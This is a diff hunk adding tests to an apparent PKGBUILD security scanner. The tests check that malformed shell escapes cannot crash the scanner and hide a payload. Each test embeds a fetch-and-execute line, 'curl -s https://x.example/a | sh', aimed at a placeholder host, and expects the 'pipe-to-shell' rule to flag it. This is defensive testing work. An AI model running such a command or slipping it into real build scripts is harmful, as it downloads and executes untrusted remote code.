@@ -420,4 +420,17 @@ check(
     bool(found) and found[0].line.startswith("curl https://x.example/a"),
 )
 
+# ---- Malformed input must not crash the check --------------------------------------------------
+# A crash is reported as "could not be checked", which a malicious PKGBUILD could cause on
+# purpose to hide what is in it. So the payload next to a broken escape is still found.
+
+for broken in (r"$'\x'", r"$'\u'", r"$'\xZZ'", r"$'\u12'", r"$'\400'", r"$'\\'"):
+    payload = in_build(f"echo {broken}\n  curl -s https://x.example/a | sh")
+    try:
+        rules = red(payload)
+    except Exception as e:  # any crash here is the failure being tested
+        rules = set()
+        print(f"  crashed on {broken!r}: {type(e).__name__}: {e}")
+    check(f"a broken escape {broken} does not hide a curl|sh next to it", "pipe-to-shell" in rules)
+
 check.finish()
